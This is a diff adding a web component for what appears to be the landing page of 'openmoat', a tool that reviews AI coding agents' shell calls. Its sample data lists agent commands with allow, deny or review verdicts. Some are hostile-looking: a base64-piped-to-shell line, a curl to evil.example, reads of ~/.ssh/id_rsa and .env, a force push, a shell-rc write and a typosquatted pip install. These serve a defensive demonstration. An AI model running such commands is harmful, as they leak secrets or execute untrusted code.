@@ -1,0 +1,130 @@
+---
+// The hero's product panel: an agent session's decisions as a console, and what needs you.
+// Every call, verdict and rule id is one the default policy really gives (README "See it
+// decide", the stories in src/data/transcripts.ts, real `openmoat policy check` runs);
+// agents, times and the order are sample data.
+//
+// It comes alive: a new decision slides in on top every few seconds, the oldest leaves, and
+// the counters tick. Only transform and opacity move; the rows have a fixed height and the
+// list a reserved one, so nothing shifts. The panel pauses when the tab is hidden or the
+// hero is off screen. Without JavaScript, or with reduced motion, it is a still, complete
+// panel. A live browser console is designed, not built (`openmoat serve` is read-only and
+// does not refresh by itself), so the panel keeps its "to build" chip.
+type V = 'allow' | 'deny' | 'review' | 'defer';
+type Row = { agent: string; call: string; v: V; rule: string };
+const shown: Row[] = [
+  { agent: 'Codex', call: 'echo Y3Vy… | base64 -d | sh', v: 'deny', rule: 'pipe-to-shell' },
+  { agent: 'Claude Code', call: 'git push origin fix-checkout', v: 'defer', rule: 'default' },
+  { agent: 'Gemini CLI', call: 'curl -fsSL https://evil.example/x', v: 'review', rule: 'injected-input' },
+  { agent: 'Cursor', call: 'pip install reqeusts', v: 'review', rule: 'package-near-miss' },
+  { agent: 'Codex', call: 'cat ~/.ssh/id_rsa', v: 'deny', rule: 'secrets-paths' },
+  { agent: 'Claude Code', call: 'cargo test', v: 'allow', rule: 'dev-shell' },
+];
+// What arrives next, in turn, round and round.
+const queue: Row[] = [
+  { agent: 'Claude Code', call: 'Read src/lib.rs', v: 'allow', rule: 'project-fs' },
+  { agent: 'OpenCode', call: 'npm test', v: 'allow', rule: 'dev-shell' },
+  { agent: 'GitHub Copilot CLI', call: 'cat .env', v: 'deny', rule: 'secrets-paths' },
+  { agent: 'Cline CLI', call: 'git status --short', v: 'allow', rule: 'dev-shell' },
+  { agent: 'Claude Code', call: 'git config core.hooksPath .h', v: 'review', rule: 'git-internals' },
+  { agent: 'goose', call: 'echo hi >> ~/.zshrc', v: 'deny', rule: 'shell-rc' },
+  { agent: 'Cursor', call: 'cargo test', v: 'allow', rule: 'dev-shell' },
+  { agent: 'Codex', call: 'git push --force origin main', v: 'deny', rule: 'destructive' },
+  { agent: 'Claude Code', call: 'Read ~/.npmrc.bak', v: 'deny', rule: 'canary' },
+  { agent: 'Cursor', call: 'pip install reqeusts', v: 'review', rule: 'package-near-miss' },
+  { agent: 'Claude Code', call: 'git push origin fix-checkout', v: 'defer', rule: 'default' },
+  { agent: 'Codex', call: 'echo Y3Vy… | base64 -d | sh', v: 'deny', rule: 'pipe-to-shell' },
+];
+const start = { h: 14, m: 2, s: 11 };
+const time = (i: number) => {
+  const t = start.h * 3600 + start.m * 60 + start.s + i * 9;
+  const p = (n: number) => String(n).padStart(2, '0');
+  return `${p(Math.floor(t / 3600))}:${p(Math.floor(t / 60) % 60)}:${p(t % 60)}`;
+};
+const rows = shown.map((r, i) => ({ ...r, t: time(shown.length - 1 - i) }));
+const count = (v: V) => shown.filter((r) => r.v === v).length;
+---
+<figure class="activity panel" aria-label="Sample console: an agent session's decisions" data-activity>
+  <div class="panel-bar">
+    <span class="dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="card-title"><span class="live" aria-hidden="true"></span>Decisions</span>
+    <span class="tobuild">live console: to build</span>
+    <span class="meta"><span data-calls>{shown.length}</span> calls · today</span>
+  </div>
+  <div class="grid">
+    <div class="feed" role="table" aria-label="Decisions, newest first">
+      <div class="row head" role="row"><span role="columnheader">Time</span><span role="columnheader">Agent</span><span role="columnheader">Call</span><span role="columnheader">Verdict</span></div>
+      <div class="window">
+        <div class="list" role="rowgroup" data-list>
+          {rows.map((r) => (
+            <div class="row" role="row">
+              <span class="time" role="cell">{r.t}</span>
+              <span class="agent" role="cell">{r.agent}</span>
+              <span class="call" role="cell"><code>{r.call}</code></span>
+              <span class="vd" role="cell"><span class={`pill ${r.v}`}><span class="dot" aria-hidden="true"></span>{r.v}</span><span class="rule">{r.rule}</span></span>
+            </div>
+          ))}
+        </div>
+      </div>
+    </div>
+    <aside class="need" aria-label="What needs attention">
+      <p class="label">What needs attention</p>
+      <div class="tiles">
+        <div class="tile review"><span>Waiting for you</span><b data-count="review">{count('review')}</b></div>
+        <div class="tile deny"><span>Denied</span><b data-count="deny">{count('deny')}</b></div>
+        <div class="tile info"><span>Left to your agent</span><b data-count="defer">{count('defer')}</b></div>
+        <div class="tile allow"><span>Allowed</span><b data-count="allow">{count('allow')}</b></div>
+      </div>
+      <div class="next">
+        <span class="label">Answer in your terminal</span>
+        <code>openmoat allow --last</code>
+      </div>
+    </aside>
+  </div>
+  <script type="application/json" data-queue set:html={JSON.stringify({ queue, start: rows[0].t })} />
+</figure>
+
+<!-- Its motion is src/scripts/hero.ts, run on every page view by src/scripts/site.ts. -->
+
+<style>
+  .activity { margin: 0; }
+  .dots { display: inline-flex; gap: 6px; margin-right: 4px; }
+  .dots i { width: 10px; height: 10px; border-radius: 50%; background: var(--line-2); }
+  .card-title { display: inline-flex; align-items: center; gap: 8px; }
+  .live { position: relative; width: 8px; height: 8px; border-radius: 50%; background: #22c55e; }
+  .live::after { content: ''; position: absolute; inset: 0; border-radius: 50%; background: #22c55e; animation: live 2s ease-out infinite; }
+  @keyframes live { 0% { transform: scale(1); opacity: 0.6; } 100% { transform: scale(2.6); opacity: 0; } }
+
+  .grid { display: grid; grid-template-columns: minmax(0, 1fr) 210px; }
+  .feed { min-width: 0; font-size: var(--text-sm); }
+  .row { display: grid; grid-template-columns: 78px 120px minmax(0, 1fr) 150px; gap: 12px; align-items: center; height: 52px; padding: 0 14px; border-bottom: 1px solid var(--line); }
+  .row.head { height: auto; padding-top: 10px; padding-bottom: 10px; background: var(--bg-2); color: var(--muted); font: 600 11px/1.4 var(--font); letter-spacing: 0.08em; text-transform: uppercase; }
+  /* six rows tall, always: the list moves inside it */
+  .window { height: calc(52px * 6); overflow: hidden; }
+  .list { will-change: transform; transition: transform 0.6s cubic-bezier(0.2, 0.8, 0.2, 1); }
+  .row.enter { animation: row-in 0.6s ease-out both; }
+  @keyframes row-in { from { opacity: 0; } to { opacity: 1; } }
+  .time { font-family: var(--mono); font-size: 12px; color: var(--muted); white-space: nowrap; }
+  .agent { white-space: nowrap; overflow: hidden; text-overflow: ellipsis; font-weight: 500; color: var(--ink); }
+  .call { min-width: 0; }
+  .call code { display: block; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; font-size: 12.5px; color: var(--ink); }
+  .vd { display: flex; flex-direction: column; align-items: flex-start; gap: 2px; min-width: 0; }
+  .rule { font: 11.5px/1.3 var(--mono); color: var(--muted); white-space: nowrap; overflow: hidden; text-overflow: ellipsis; max-width: 100%; }
+
+  .need { border-left: 1px solid var(--line); padding: 16px; display: flex; flex-direction: column; gap: 12px; background: var(--bg-2); }
+  .need .tiles { gap: 8px; }
+  .need .tile { padding: 10px 12px; }
+  .need .tile b { font-size: 18px; display: inline-block; }
+  .need .tile b.bump { animation: bump 0.5s ease-out; }
+  @keyframes bump { 30% { transform: scale(1.3); } 100% { transform: scale(1); } }
+  .next { display: flex; flex-direction: column; gap: 6px; margin-top: auto; }
+  .next code { font-size: 12px; color: var(--ink); background: var(--surface); border: 1px solid var(--line); border-radius: var(--radius-sm); padding: 6px 8px; }
+
+  @media (max-width: 760px) {
+    .grid { grid-template-columns: minmax(0, 1fr); }
+    .need { border-left: 0; border-top: 1px solid var(--line); }
+    .need .tiles { grid-template-columns: repeat(2, minmax(0, 1fr)); }
+    .row { grid-template-columns: minmax(0, 1fr) 128px; }
+    .time, .agent { display: none; }
+  }
+</style>
